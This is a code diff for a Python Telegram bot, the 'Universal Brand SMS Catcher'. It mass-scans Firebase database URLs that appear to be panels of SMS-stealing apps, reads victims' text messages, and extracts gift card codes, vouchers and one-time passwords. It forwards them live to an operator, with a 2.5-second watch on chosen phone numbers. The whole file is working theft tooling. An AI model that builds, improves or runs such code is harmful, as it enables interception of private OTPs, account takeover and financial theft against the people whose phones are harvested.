+TG_SEND_LOCK = threading.Lock()
+
+
+def send_tg(chat_id, text, reply_markup=None, is_priority=False):
+    global LAST_TG_SEND_TS
+    if not chat_id:
+        return
+    with TG_SEND_LOCK:
+        min_gap = 0.15 if is_priority else 0.45
+        elapsed = time.time() - LAST_TG_SEND_TS
+        if elapsed < min_gap:
+            time.sleep(min_gap - elapsed)
+
+        payload = {
+            "chat_id": chat_id,
+            "text": text,
+            "parse_mode": "HTML",
+            "disable_web_page_preview": True
+        }
+        if reply_markup:
+            payload["reply_markup"] = json.dumps(reply_markup)
+        try:
+            r = HTTP.post(f"{TG_API}/sendMessage", data=payload, timeout=10)
+            if r.status_code == 429:
+                retry_after = int(r.json().get("parameters", {}).get("retry_after", 5))
+                time.sleep(min(retry_after, 15))
+                HTTP.post(f"{TG_API}/sendMessage", data=payload, timeout=10)
+            LAST_TG_SEND_TS = time.time()
+        except Exception:
+            pass
+
+
+def format_tier_alert(tier, sender, phone, panel_url, amt, payloads, links, full_body, sms_time_lbl="", category=""):
+    if tier == 0:
+        header = "⚡💎 <b>PRIORITY TRAINED SAMPLE MATCH!</b> 💎⚡"
+    elif tier == 1:
+        header = "🚨🔴 <b>HIGH VALUE GIFT / CREDIT!</b> 🔴🚨"
+    elif tier == 2:
+        header = "🟡⭐ <b>MID-VALUE GIFT / VOUCHER!</b> ⭐🟡"
+    else:
+        header = "🟢🎁 <b>GIFT CARD / SITE CREDIT CAUGHT!</b> 🎁🟢"
+
+    val_line = f"💰 <b>Value:</b> <code>₹{amt:g}</code>\n" if amt is not None else ""
+    code_line = f"🎟️ <b>Code/Card:</b> <code>{esc(', '.join(payloads))}</code>\n" if payloads else ""
+    link_line = f"🔗 <b>Link:</b> {esc(links[0])}\n" if links else ""
+    time_line = f"🕒 <b>SMS Time:</b> <code>{esc(sms_time_lbl or ist_str())}</code>\n"
+    cat_line = f"🏷️ <b>Source:</b> <code>{esc(category)}</code>\n" if category else ""
+    short_p = panel_url.replace("https://", "").split(".")[0]
+
+    return (
+        f"{header}\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"🏷️ <b>Sender:</b> <code>{esc(sender)}</code>\n"
+        f"📱 <b>Mobile/Dev:</b> <code>{esc(phone)}</code> | 📡 <code>{esc(short_p)}</code>\n"
+        f"{time_line}{cat_line}{val_line}{code_line}{link_line}"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"📩 <b>Full Original SMS:</b>\n"
+        f"<code>{esc(full_body[:1500])}</code>"
+    )
+
+
+def main_keyboard():
+    mode_lbl = "🖥️ Mode: RENDER (512MB)" if CONFIG.get("run_mode") == "RENDER" else "🖥️ Mode: GITHUB (7GB)"
+    return {
+        "keyboard": [
+            [{"text": "▶️ Start Catcher"}, {"text": "🛑 Stop Catcher"}],
+            [{"text": "📊 Live Stats"}, {"text": "📜 Snipe & Block Logs"}],
+            [{"text": "📩 Live SMS / OTP Watch"}, {"text": "📈 Top Reward Sites"}],
+            [{"text": "🧪 Train Sample"}, {"text": mode_lbl}],
+            [{"text": "⭐ VIP Senders"}, {"text": "⚙️ Settings"}]
+        ],
+        "resize_keyboard": True
+    }
+
+
+def build_stats_text():
+    now_t = time.time()
+    ram_mb = get_ram_mb()
+    with STATE_LOCK:
+        st = dict(CONFIG.get("stats", {}))
+        panels = list(CONFIG.get("panels", []))
+        th = CONFIG.get("threads", 90)
+        lat_w = CONFIG.get("latest_window", 25)
+        s_on = CONFIG.get("sched_on", True)
+        s_st = CONFIG.get("sched_start", 14)
+        s_en = CONFIG.get("sched_end", 22)
+        watches = list(CONFIG.get("live_watches", []))
+        allow_cnt = len(CONFIG.get("allow_samples", []))
+        mode_str = CONFIG.get("run_mode", "GITHUB")
+
+    total_devs = len(KNOWN_DEVICES)
+    real_nums = sum(1 for v in KNOWN_DEVICES.values() if v.get("real"))
+    online_devs = sum(1 for v in KNOWN_DEVICES.values() if v.get("online"))
+    offline_devs = max(0, total_devs - online_devs)
+
+    blocked_3h_cnt = sum(1 for p in panels if PANEL_SKIP_UNTIL.get(p, {}).get("until", 0) > now_t)
+    active_cnt = max(0, len(panels) - blocked_3h_cnt)
+
+    eng_lbl = "🟢 RUNNING" if ENGINE_RUNNING else "🔴 STOPPED"
+    win_lbl = f"{int(s_st):02d}:00–{int(s_en):02d}:00 IST" if s_on else "OFF (24/7)"
+    w_lbl = ", ".join(watches) if watches else "None"
+
+    return (
+        f"🎁 <b>Universal Brand SMS Catcher</b>\n"
+        f"<i>({ist_str()})</i>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"⚡ <b>Engine:</b> {eng_lbl} | 🧠 <b>RAM:</b> <code>{ram_mb:.1f} MB</code> ({mode_str})\n"
+        f"🔄 <b>Live Activity:</b> <code>{esc(CURRENT_ACTION)}</code>\n"
+        f"⏰ <b>Window:</b> <code>{win_lbl}</code> | <b>Last Speed:</b> <code>{LAST_CYCLE_SEC:.1f}s</code>\n"
+        f"📱 <b>Devices:</b> <code>{total_devs}</code> (🟢 On: <code>{online_devs}</code> | ⚫ Off: <code>{offline_devs}</code> | 📞 Nums: <code>{real_nums}</code>)\n"
+        f"⚙️ <b>Threads:</b> <code>{th}</code> | <b>Latest SMS:</b> <code>{lat_w}</code> | <b>Codes Seen:</b> <code>{len(SEEN_REWARD_CODE_SET)}</code>\n"
+        f"🔥 <b>Panels ({len(panels)}):</b> ✅ Active: <code>{active_cnt}</code> | 🧊 3h-Blocked: <code>{blocked_3h_cnt}</code>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"🎯 <b>Caught:</b> <code>{st.get('caught', 0)}</code> (💎 Prio: <code>{st.get('priority_caught', 0)}</code> | 🚨 T1: <code>{st.get('t1', 0)}</code> | 🟡 T2: <code>{st.get('t2', 0)}</code> | 🟢 T3: <code>{st.get('t3', 0)}</code>)\n"
+        f"🛡️ <b>Blocked:</b> <code>{st.get('blocked', 0)}</code> (🎭 Spoof: <code>{st.get('spoof_blocked', 0)}</code> | ♻️ Dup: <code>{st.get('dup_skipped', 0)}</code>)\n"
+        f"🧪 <b>Trained Samples:</b> <code>{allow_cnt}</code> | 📩 <b>Watch:</b> <code>{esc(w_lbl)}</code>\n"
+        f"📡 <b>Scans Done:</b> <code>{SCAN_COUNT}</code> | ☁️ <b>Sync:</b> <code>{esc(LAST_CLOUD_SYNC)}</code>"
+    )
+
+
+def in_schedule_window():
+    with STATE_LOCK:
+        if not CONFIG.get("sched_on", True):
+            return True
+        st = int(CONFIG.get("sched_start", 14))
+        en = int(CONFIG.get("sched_end", 22))
+    hr = ist_now().hour
+    if st <= en:
+        return st <= hr < en
+    return hr >= st or hr < en
+
+
+def fast_watch_worker():
+    """Dedicated 2.5-second fast-lane poller so Live Watch OTPs arrive immediately."""
+    while True:
+        time.sleep(2.5)
+        if not ENGINE_RUNNING or not FIRST_SCAN_SEEDED:
+            continue
+        with STATE_LOCK:
+            watches = list(CONFIG.get("live_watches", []))
+            latest_win = int(CONFIG.get("latest_window", 25))
+        if not watches:
+            continue
+
+        targets = set()
+        with STATE_LOCK:
+            for w in watches:
+                w_clean = re.sub(r"\D", "", str(w))
+                lookup_key = w_clean[-10:] if len(w_clean) >= 10 else str(w).strip()
+                for loc in PHONE_LOCATIONS.get(lookup_key, set()):
+                    targets.add(loc)
+
+        for panel_url, bucket, raw_dev_id in list(targets)[:15]:
+            try:
+                node_path = f"/{bucket}/{raw_dev_id}.json" if bucket and bucket != "root" else f"/{raw_dev_id}.json"
+                r = HTTP.get(panel_url + node_path, timeout=3.5)
+                if r.status_code != 200 or not isinstance(r.json(), dict):
+                    continue
+                dev_obj = r.json()
+                sms_list = get_sms_entries(dev_obj, latest_win)
+                ph_10 = ID_TO_PHONE_CACHE.get((panel_url, raw_dev_id)) or extract_phone_from_node(raw_dev_id, dev_obj, sms_list)
+                disp_ph = f"{ph_10} (ID:{raw_dev_id[:8]})" if (ph_10 and ph_10 != raw_dev_id) else (ph_10 or f"ID:{raw_dev_id[:12]}")
+
+                for _, m in sms_list[-5:]:
+                    if not isinstance(m, dict):
+                        continue
+                    snd = m.get("sender") or m.get("address") or ""
+                    bdy = m.get("body") or m.get("message") or m.get("msg") or m.get("text") or ""
+                    if not bdy:
+                        continue
+                    mh = hashlib.sha1(f"{snd}|{ph_10 or raw_dev_id}|{bdy}".encode("utf-8", errors="ignore")).hexdigest()
+                    if not remember_msg_hash(mh):
+                        continue
+                    short_p = panel_url.replace("https://", "").split(".")[0]
+                    send_tg(
+                        ADMIN_CHAT_ID,
+                        f"⚡📩 <b>FAST LIVE SMS / OTP MATCH!</b>\n"
+                        f"🏷️ <b>Sender:</b> <code>{esc(snd)}</code>\n"
+                        f"📱 <b>Mobile/Dev:</b> <code>{esc(disp_ph)}</code> | 📡 <code>{esc(short_p)}</code>\n"
+                        f"🕒 <b>Time:</b> <code>{ist_str()}</code>\n"
+                        f"━━━━━━━━━━━━━━━━━━━━\n"
+                        f"<code>{esc(bdy[:1200])}</code>",
+                        is_priority=True
+                    )
+            except Exception:
+                pass
+
+
+def scanner_worker():
+    global ENGINE_RUNNING, FIRST_SCAN_SEEDED, CURRENT_ACTION, LAST_CYCLE_SEC, SCAN_COUNT
+    while True:
+        if not ENGINE_RUNNING:
+            CURRENT_ACTION = "Stopped (Press Start Catcher)"
+            time.sleep(1.5)
+            continue
+
+        if not in_schedule_window():
+            with STATE_LOCK:
+                s_st = int(CONFIG.get("sched_start", 14))
+                s_en = int(CONFIG.get("sched_end", 22))
+            CURRENT_ACTION = f"Sleeping (Active {s_st:02d}:00–{s_en:02d}:00 IST)"
+            time.sleep(10)
+            continue
+
+        with STATE_LOCK:
+            panels = list(CONFIG.get("panels", []))
+            threads = int(CONFIG.get("threads", 90))
+            min_sms = int(CONFIG.get("min_sms", 1))
+            latest_win = int(CONFIG.get("latest_window", 25))
+            watches = list(CONFIG.get("live_watches", []))
+
+        if not panels:
+            CURRENT_ACTION = "No Panels Added (Use ADDPANELS or upload fb.txt)"
+            time.sleep(3)
+            continue
+
+        SCAN_COUNT += 1
+        t_start = time.time()
+        done_p = 0
+        total_p = len(panels)
+        CURRENT_ACTION = f"Scanning Cycle #{SCAN_COUNT} (0/{total_p} panels)..."
+
+        batch_hits = []
+        batch_watches = []
+
+        max_w = max(1, min(threads, total_p))
+        with ThreadPoolExecutor(max_workers=max_w) as ex:
+            futs = {
+                ex.submit(scan_single_panel, idx, url, min_sms, latest_win, watches): idx
+                for idx, url in enumerate(panels)
+            }
+            for fut in as_completed(futs):
+                done_p += 1
+                if done_p % 100 == 0 or done_p == total_p:
+                    CURRENT_ACTION = f"Scanning Cycle #{SCAN_COUNT} ({done_p}/{total_p} panels)..."
+                try:
+                    _, h_list, w_list = fut.result()
+                    batch_hits.extend(h_list)
+                    batch_watches.extend(w_list)
+                except Exception:
+                    pass
+
+        LAST_CYCLE_SEC = time.time() - t_start
+
+        if not FIRST_SCAN_SEEDED:
+            FIRST_SCAN_SEEDED = True
+            real_n = sum(1 for v in KNOWN_DEVICES.values() if v.get("real"))
+            on_n = sum(1 for v in KNOWN_DEVICES.values() if v.get("online"))
+            blk_3h = sum(1 for p in panels if PANEL_SKIP_UNTIL.get(p, {}).get("until", 0) > time.time())
+            CURRENT_ACTION = f"Baseline Ready ({LAST_CYCLE_SEC:.1f}s) - Watching Live..."
+            send_tg(
+                ADMIN_CHAT_ID,
+                f"✅ <b>Universal Catcher Online!</b>\n"
+                f"📡 <b>Baseline (<code>{LAST_CYCLE_SEC:.1f}s</code>):</b> <code>{len(KNOWN_DEVICES)}</code> devs "
+                f"(🟢 <code>{on_n}</code> On | 📞 <code>{real_n}</code> Nums) | Latest <code>{latest_win}</code> SMS/dev\n"
+                f"🧊 <b>3h-Blocked Dead/Empty:</b> <code>{blk_3h}</code> panels | 🧠 <b>RAM:</b> <code>{get_ram_mb():.1f} MB</code>\n"
+                f"🛡️ Hard DLT Gate + Anti-Spoof + 2.5s Fast Watch Active | 💎 Trained Samples = Top Priority.",
+                main_keyboard(),
+                is_priority=True
+            )
+            save_state()
+        else:
+            batch_hits.sort(key=lambda item: item[0])
+            for tier, is_prio, sender, ph_lbl, p_url, amt, payloads, links, full_body, sms_time_lbl, cat_lbl in batch_hits:
+                with STATE_LOCK:
+                    CONFIG["stats"]["caught"] = CONFIG["stats"].get("caught", 0) + 1
+                    if is_prio:
+                        CONFIG["stats"]["priority_caught"] = CONFIG["stats"].get("priority_caught", 0) + 1
+                    else:
+                        t_key = f"t{tier}"
+                        CONFIG["stats"][t_key] = CONFIG["stats"].get(t_key, 0) + 1
+                    site_key = sender.split("-")[1] if "-" in sender else sender
+                    sh_map = CONFIG.setdefault("site_hits", {})
+                    sh_map[site_key] = sh_map.get(site_key, 0) + 1
+
+                alert_msg = format_tier_alert(
+                    tier, sender, ph_lbl, p_url, amt, payloads, links, full_body, sms_time_lbl, cat_lbl
+                )
+                send_tg(ADMIN_CHAT_ID, alert_msg, is_priority=(is_prio or tier <= 1))
+
+            for w_term, sender, ph_lbl, p_url, full_body in batch_watches:
+                short_p = p_url.replace("https://", "").split(".")[0]
+                send_tg(
+                    ADMIN_CHAT_ID,
+                    f"📩 <b>LIVE SMS / OTP MATCH!</b> (<code>{esc(w_term)}</code>)\n"
+                    f"🏷️ <b>Sender:</b> <code>{esc(sender)}</code>\n"
+                    f"📱 <b>Mobile/Dev:</b> <code>{esc(ph_lbl)}</code> | 📡 <code>{esc(short_p)}</code>\n"
+                    f"🕒 <b>Time:</b> <code>{ist_str()}</code>\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"<code>{esc(full_body[:1200])}</code>",
+                    is_priority=True
+                )
+
+            if batch_hits or batch_watches:
+                save_state()
+
+            CURRENT_ACTION = f"Watching Live (Cycle #{SCAN_COUNT} done in {LAST_CYCLE_SEC:.1f}s)"
+            time.sleep(1.0)
+
+
+def handle_message(msg):
+    global ADMIN_CHAT_ID, ENGINE_RUNNING, FIRST_SCAN_SEEDED
+    chat_id = str(msg.get("chat", {}).get("id", ""))
+    if not chat_id:
+        return
+    if not ADMIN_CHAT_ID:
+        ADMIN_CHAT_ID = chat_id
+    elif chat_id != ADMIN_CHAT_ID:
+        return
+
+    doc = msg.get("document")
+    if doc and str(doc.get("file_name", "")).lower().endswith(".txt"):
+        try:
+            fi = HTTP.get(f"{TG_API}/getFile?file_id={doc['file_id']}", timeout=10).json()
+            fpath = fi["result"]["file_path"]
+            raw = HTTP.get(f"https://api.telegram.org/file/bot{BOT_TOKEN}/{fpath}", timeout=15).text
+            added = 0
+            with STATE_LOCK:
+                for m_u in re.findall(r"https?://[a-zA-Z0-9._-]+firebaseio\.com", raw):
+                    nu = normalize_fb_url(m_u)
+                    if nu and nu not in CONFIG["panels"]:
+                        CONFIG["panels"].append(nu)
+                        added += 1
+                tot = len(CONFIG["panels"])
+            save_state()
+            send_tg(chat_id, f"✅ <b>{added} Panels Added!</b> Total: <code>{tot}</code>", main_keyboard(), is_priority=True)
+        except Exception as e:
+            send_tg(chat_id, f"❌ File upload error: <code>{esc(e)}</code>", main_keyboard())
+        return
+
+    txt = (msg.get("text") or "").strip()
+    if not txt:
+        return
+    up = txt.upper()
+
+    mode = USER_INPUT_MODE.get(chat_id)
+    if mode and not txt.startswith("/") and txt not in (
+        "▶️ Start Catcher", "🛑 Stop Catcher", "📊 Live Stats", "⚙️ Settings"
+    ):
+        USER_INPUT_MODE.pop(chat_id, None)
+        if mode == "TRAIN_ALLOW":
+            with STATE_LOCK:
+                CONFIG["allow_samples"].append(txt[:400])
+            save_state()
+            send_tg(
+                chat_id,
+                f"💎 <b>Priority Sample Trained (ALLOW)!</b>\n"
+                f"🔍 <b>Pattern:</b> <code>{esc(normalize_sms_template(txt)[:240])}</code>\n"
+                f"✅ Hard DLT Gate + Anti-Spoof ke saath milte-julte naye codes sabse pehle aayenge.",
+                main_keyboard(),
+                is_priority=True
+            )
+            return
+        elif mode == "TRAIN_BLOCK":
+            with STATE_LOCK:
+                CONFIG["block_samples"].append(txt[:400])
+            save_state()
+            send_tg(chat_id, "🚫 <b>Sample Trained (BLOCK)!</b>", main_keyboard(), is_priority=True)
+            return
+        elif mode == "ADD_PANELS":
+            added = 0
+            with STATE_LOCK:
+                for m_u in re.findall(r"https?://[a-zA-Z0-9._-]+firebaseio\.com", txt):
+                    nu = normalize_fb_url(m_u)
+                    if nu and nu not in CONFIG["panels"]:
+                        CONFIG["panels"].append(nu)
+                        added += 1
+                tot = len(CONFIG["panels"])
+            save_state()
+            send_tg(chat_id, f"✅ <b>{added} Panels Added!</b> Total: <code>{tot}</code>", main_keyboard(), is_priority=True)
+            return
+        elif mode == "LIVE_WATCH":
+            if up == "CLEAR_WATCH":
+                with STATE_LOCK:
+                    CONFIG["live_watches"] = []
+                save_state()
+                send_tg(chat_id, "🗑️ <b>Live Watch cleared.</b>", main_keyboard())
+            else:
+                with STATE_LOCK:
+                    if txt not in CONFIG["live_watches"]:
+                        CONFIG["live_watches"].append(txt)
+                save_state()
+                send_tg(chat_id, f"⚡👀 <b>2.5s Fast Live Watch Active:</b> <code>{esc(txt)}</code>", main_keyboard())
+            return
+
+    if txt in ("/start", "📊 Live Stats"):
+        send_tg(chat_id, build_stats_text(), main_keyboard(), is_priority=True)
+    elif txt == "▶️ Start Catcher":
+        ENGINE_RUNNING = True
+        send_tg(chat_id, "🚀 <b>Universal Brand SMS Catcher Started!</b>", main_keyboard(), is_priority=True)
+    elif txt == "🛑 Stop Catcher":
+        ENGINE_RUNNING = False
+        send_tg(chat_id, "🛑 <b>Catcher Stopped.</b>", main_keyboard(), is_priority=True)
+    elif txt == "📈 Top Reward Sites":
+        with STATE_LOCK:
+            sh = dict(CONFIG.get("site_hits", {}))
+        if not sh:
+            send_tg(chat_id, "📈 Abhi tak koi reward site record nahi hui hai.", main_keyboard(), is_priority=True)
+        else:
+            top_list = sorted(sh.items(), key=lambda x: x[1], reverse=True)[:15]
+            lines = [f"{i}. <b>{esc(k)}</b> — <code>{v}</code> hits" for i, (k, v) in enumerate(top_list, 1)]
+            send_tg(chat_id, "📈 <b>Top Reward Brands / Sites:</b>\n━━━━━━━━━━━━━━━━━━━━\n" + "\n".join(lines), main_keyboard(), is_priority=True)
+    elif txt.startswith("🖥️ Mode:"):
+        with STATE_LOCK:
+            cur_m = CONFIG.get("run_mode", "GITHUB")
+            if cur_m == "GITHUB":
+                CONFIG["run_mode"] = "RENDER"
+                CONFIG["threads"] = 25
+            else:
+                CONFIG["run_mode"] = "GITHUB"
+                CONFIG["threads"] = 90
+            new_m = CONFIG["run_mode"]
+            new_th = CONFIG["threads"]
+        save_state()
+        send_tg(chat_id, f"🖥️ <b>Mode Switched to {new_m}</b> (Threads: <code>{new_th}</code> | RAM: <code>{get_ram_mb():.1f} MB</code>)", main_keyboard(), is_priority=True)
+    elif txt == "🧪 Train Sample":
+        send_tg(
+            chat_id,
+            "🧪 <b>Train Sample Menu:</b>\n"
+            "• <code>TRAIN_ALLOW</code> — Naya gift/voucher/credit SMS format sikhayein (Priority #1)\n"
+            "• <code>TRAIN_BLOCK</code> — Naya spam/fake SMS format block sikhayein\n"
+            "• <code>CLEAR_SAMPLES</code> — Saare trained samples clear karein",
+            main_keyboard(),
+            is_priority=True
+        )
+    elif up == "TRAIN_ALLOW":
+        USER_INPUT_MODE[chat_id] = "TRAIN_ALLOW"
+        send_tg(chat_id, "💎 <b>Apna sample Gift Card / Voucher / Credit SMS paste karein:</b>", is_priority=True)
+    elif up == "TRAIN_BLOCK":
+        USER_INPUT_MODE[chat_id] = "TRAIN_BLOCK"
+        send_tg(chat_id, "🚫 <b>Woh Spam SMS paste karein</b> jise block karwana hai:", is_priority=True)
+    elif up == "CLEAR_SAMPLES":
+        with STATE_LOCK:
+            CONFIG["allow_samples"] = []
+            CONFIG["block_samples"] = []
+        save_state()
+        send_tg(chat_id, "🗑️ <b>Trained Samples cleared.</b>", main_keyboard(), is_priority=True)
+    elif txt == "⭐ VIP Senders":
+        with STATE_LOCK:
+            vips = ", ".join(CONFIG.get("vip_senders", []))
+        send_tg(chat_id, f"⭐ <b>VIP DLT Senders:</b>\n<code>{esc(vips)}</code>\n\n• <code>ADDVIP BRAND</code> | <code>DELVIP BRAND</code>", main_keyboard(), is_priority=True)
+    elif txt == "📩 Live SMS / OTP Watch":
+        USER_INPUT_MODE[chat_id] = "LIVE_WATCH"
+        send_tg(chat_id, "📩 <b>Watch ke liye 10-digit Mobile Number / ID / Brand bhejein (ya <code>CLEAR_WATCH</code>):</b>", is_priority=True)
+    elif txt == "📜 Snipe & Block Logs":
+        with STATE_LOCK:
+            logs = list(BLOCK_LOGS)[-15:]
+        if not logs:
+            send_tg(chat_id, "📜 Koi block log nahi hai.", main_keyboard(), is_priority=True)
+        else:
+            lines = [f"[{x['time']}] 🚫 <b>{esc(x['sender'])}</b> (<i>{esc(x['reason'])}</i>): {esc(x['body'])}" for x in reversed(logs)]
+            send_tg(chat_id, "\n\n".join(lines)[:3900], main_keyboard(), is_priority=True)
+    elif txt == "⚙️ Settings":
+        with STATE_LOCK:
+            c = dict(CONFIG)
+            blks = ", ".join(c.get("blocked_senders", [])[:25])
+        send_tg(
+            chat_id,
+            f"⚙️ <b>Settings:</b> Threads <code>{c['threads']}</code> | Latest SMS <code>{c['latest_window']}</code> | 3h-Block ON\n"
+            f"🚫 <b>Blocked:</b> <code>{esc(blks)}</code>\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
+            f"• <code>SCHEDULE 14 22</code> | <code>SCHEDULE OFF</code>\n"
+            f"• <code>THREADS 90</code> | <code>LATEST 25</code> | <code>MINVAL 10</code>\n"
+            f"• <code>ADDVIP BRAND</code> | <code>DELVIP BRAND</code>\n"
+            f"• <code>BLOCK BRAND</code> | <code>UNBLOCK BRAND</code>\n"
+            f"• <code>ADDPANELS</code> | <code>RESET_CACHE</code>",
+            main_keyboard(),
+            is_priority=True
+        )
+    elif up == "ADDPANELS":
+        USER_INPUT_MODE[chat_id] = "ADD_PANELS"
+        send_tg(chat_id, "🔥 Firebase URLs paste karein ya <code>fb.txt</code> upload karein:", is_priority=True)
+    elif up == "CLEAR_WATCH":
+        with STATE_LOCK:
+            CONFIG["live_watches"] = []
+        save_state()
+        send_tg(chat_id, "🗑️ <b>Live Watch cleared.</b>", main_keyboard(), is_priority=True)
+    elif up == "SCHEDULE OFF":
+        with STATE_LOCK:
+            CONFIG["sched_on"] = False
+        save_state()
+        send_tg(chat_id, "⏰ <b>Schedule: OFF (24/7) ✅</b>", main_keyboard(), is_priority=True)
+    elif up.startswith("SCHEDULE "):
+        parts = up.split()
+        if len(parts) == 3 and parts[1].isdigit() and parts[2].isdigit():
+            with STATE_LOCK:
+                CONFIG["sched_on"] = True
+                CONFIG["sched_start"] = int(parts[1]) % 24
+                CONFIG["sched_end"] = int(parts[2]) % 24
+            save_state()
+            send_tg(chat_id, f"⏰ <b>Schedule: {int(parts[1]):02d}:00–{int(parts[2]):02d}:00 IST ✅</b>", main_keyboard(), is_priority=True)
+    elif up.startswith("THREADS "):
+        val = int(re.sub(r"\D", "", up) or 90)
+        with STATE_LOCK:
+            CONFIG["threads"] = max(10, min(160, val))
+        save_state()
+        send_tg(chat_id, f"✅ Threads: <code>{CONFIG['threads']}</code>", main_keyboard(), is_priority=True)
+    elif up.startswith("LATEST "):
+        val = int(re.sub(r"\D", "", up) or 25)
+        with STATE_LOCK:
+            CONFIG["latest_window"] = max(5, min(50, val))
+        save_state()
+        send_tg(chat_id, f"✅ Latest SMS/dev: <code>{CONFIG['latest_window']}</code>", main_keyboard(), is_priority=True)
+    elif up.startswith("MINVAL "):
+        val = float(re.sub(r"[^\d.]", "", up) or 10)
+        with STATE_LOCK:
+            CONFIG["min_val"] = val
+        save_state()
+        send_tg(chat_id, f"✅ Min Value: <code>₹{val:g}</code>", main_keyboard(), is_priority=True)
+    elif up.startswith("ADDVIP "):
+        b = re.sub(r"[^A-Z0-9]", "", up.replace("ADDVIP ", ""))
+        if b:
+            with STATE_LOCK:
+                if b not in CONFIG["vip_senders"]:
+                    CONFIG["vip_senders"].append(b)
+                if b in CONFIG["blocked_senders"]:
+                    CONFIG["blocked_senders"].remove(b)
+            save_state()
+            send_tg(chat_id, f"⭐ <b>{b}</b> VIP mein add ho gaya.", main_keyboard(), is_priority=True)
+    elif up.startswith("DELVIP "):
+        b = re.sub(r"[^A-Z0-9]", "", up.replace("DELVIP ", ""))
+        with STATE_LOCK:
+            if b in CONFIG["vip_senders"]:
+                CONFIG["vip_senders"].remove(b)
+        save_state()
+        send_tg(chat_id, f"🗑️ <b>{b}</b> VIP se hat gaya.", main_keyboard(), is_priority=True)
+    elif up.startswith("BLOCK "):
+        b = re.sub(r"[^A-Z0-9]", "", up.replace("BLOCK ", ""))
+        if b:
+            with STATE_LOCK:
+                if b not in CONFIG["blocked_senders"]:
+                    CONFIG["blocked_senders"].append(b)
+            save_state()
+            send_tg(chat_id, f"🚫 <b>{b}</b> block ho gaya.", main_keyboard(), is_priority=True)
+    elif up.startswith("UNBLOCK "):
+        b = re.sub(r"[^A-Z0-9]", "", up.replace("UNBLOCK ", ""))
+        with STATE_LOCK:
+            if b in CONFIG["blocked_senders"]:
+                CONFIG["blocked_senders"].remove(b)
+        save_state()
+        send_tg(chat_id, f"✅ <b>{b}</b> unblock ho gaya.", main_keyboard(), is_priority=True)
+    elif up == "RESET_CACHE":
+        KNOWN_DEVICES.clear()
+        ID_TO_PHONE_CACHE.clear()
+        PHONE_LOCATIONS.clear()
+        SEEN_MSG_HASHES.clear()
+        SEEN_MSG_HASH_SET.clear()
+        SEEN_REWARD_CODES.clear()
+        SEEN_REWARD_CODE_SET.clear()
+        PANEL_SKIP_UNTIL.clear()
+        FIRST_SCAN_SEEDED = False
+        send_tg(chat_id, "🔄 <b>All Caches & 3h Blocks Reset!</b>", main_keyboard(), is_priority=True)
+
+
+def poll_telegram():
+    offset = 0
+    while True:
+        try:
+            r = HTTP.get(f"{TG_API}/getUpdates", params={"offset": offset, "timeout": 25}, timeout=30)
+            if r.status_code == 200:
+                for upd in r.json().get("result", []):
+                    offset = upd["update_id"] + 1
+                    if "message" in upd:
+                        handle_message(upd["message"])
+        except Exception:
+            time.sleep(2)
+
+
+if __name__ == "__main__":
+    acquire_single_instance_lock()
+    load_state()
+    if (IS_GITHUB or IS_RENDER) and CONFIG.get("panels"):
+        ENGINE_RUNNING = True
+    threading.Thread(target=scanner_worker, daemon=True).start()
+    threading.Thread(target=fast_watch_worker, daemon=True).start()
+    poll_telegram()
